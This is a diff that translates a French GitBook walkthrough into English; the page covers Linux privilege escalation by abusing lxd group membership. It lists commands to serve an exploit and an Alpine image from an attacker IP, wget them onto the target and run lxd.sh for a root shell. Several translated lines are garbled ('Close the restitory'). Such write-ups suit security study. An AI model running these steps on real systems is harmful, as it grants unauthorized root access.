@@ -2,25 +2,25 @@
 icon: users
 ---
 
-# Groupe utilisateur (lxd) - Élévation de privilèges Linux
+# User Group (lxd) - Linux Privilege Escalation
 
 ### LXD Exploitation:
 
-**Identification de l'appartenance de l'utilisateur `ash` au groupe `lxd`** :
+**Identification of `ash` user membership in the `lxd` group**:
 
-En vérifiant les groupes auxquels l'utilisateur `ash` appartient, on remarque qu'il fait partie du groupe `lxd`, ce qui permet d'exploiter LXC pour obtenir des privilèges root.
+By checking the groups to which the user `ash` belongs, we note that he is part of the `lxd` group, which allows LXC abuse to obtain root privileges.
 
 <figure><img src="../../.gitbook/assets/image (2387).png" alt=""><figcaption></figcaption></figure>
 
-**Téléchargement et préparation de l'exploit** :
+**Download and prepare the operation**:
 
-Utilisez `searchsploit` pour obtenir le script d'exploitation correspondant à la vulnérabilité LXC (CVE-2020-16941)
+Use `searchsploit` to obtain the exploit script for the LXC vulnerability (CVE-2020-16941)
 
 <figure><img src="../../.gitbook/assets/{FE887AA8-8542-4A4A-A1DA-D821C4ADA147}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Ce script permet d'exploiter la vulnérabilité LXC pour exécuter des commandes avec des privilèges élevés.
+This script exploits the LXC vulnerability to execute commands with elevated privileges.
 
-**Contenu du script d'exploitation (46978.sh)** :
+**Exploit script content (46978.sh):**
 
 <pre class="language-bash"><code class="lang-bash">#!/usr/bin/env bash
 
@@ -64,23 +64,23 @@ else
 fi
 </code></pre>
 
-* Le script permet de créer un conteneur LXC avec des privilèges élevés, ce qui nous permet d'obtenir un accès root sur la machine cible.
+* The script creates an elevated LXC container and provides root access on the target machine.
 
-**Téléchargement du fichier d'image Alpine et du script:**
+**Download Alpine image file and script:**
 
-Clonez le repository contenant les fichiers nécessaires à l'exploitation et transférez-les à votre machine via un serveur HTTP local.
+Close the restitory containing the files needed for the operation and transfer them to your machine via a local HTTP server.
 
 ```bash
 git clone https://github.com/saghul/lxd-alpine-builder
 ```
 
-Démarrez un serveur HTTP local pour servir le fichier et le script
+Start a local HTTP server to serve the file and script
 
 ```bash
 python3 -m http.server 80
 ```
 
-Sur votre machine cible, téléchargez le script et le fichier d'image :
+On your target machine, download the script and image file:
 
 ```bash
 cd /tmp
@@ -90,17 +90,17 @@ wget http://10.10.14.7/alpine-v3.13-x86_64-20210218_0139.tar.gz
 
 <figure><img src="../../.gitbook/assets/{1C54AE33-E047-4798-8C04-ACDA4DDA239B}.png" alt=""><figcaption></figcaption></figure>
 
-**Mise à jour du PATH** :
+** PATH Update**:
 
-Adaptez le `PATH` pour s'assurer que les commandes LXC sont correctement interprétées.
+Adapt the `PATH` to ensure that the LXC commands are correctly interpreted.
 
 ```bash
 export PATH=/home/jordan/.local/bin:/snap/bin:/usr/sandbox:/opt/nvim-linux64/bin:/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games:/usr/share/games:/usr/local/sbin:/usr/sbin:/sbin:/opt/kitty/bin:/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games:/home/jordan/.fzf/bin:/usr/local/bin
 ```
 
-**Exécution du script d'exploitation**
+**Operating script execution**
 
-Exécutez le script avec le fichier d'image Alpine téléchargé pour exploiter la vulnérabilité et obtenir un shell root :
+Run the script with the downloaded Alpine image file to exploit the vulnerability and get a root shell:
 
 ```bash
 ./lxd.sh -f alpine-v3.13-x86_64-20210218_0139.tar.gz
@@ -110,4 +110,4 @@ Exécutez le script avec le fichier d'image Alpine téléchargé pour exploiter 
 
 <figure><img src="../../.gitbook/assets/image (2388).png" alt=""><figcaption></figcaption></figure>
 
-Pour sortir du conteneur, il suffit de se rendre dans le répertoire `/mnt/root`.
+To get out of the container, just go to the `/mnt/root` directory.
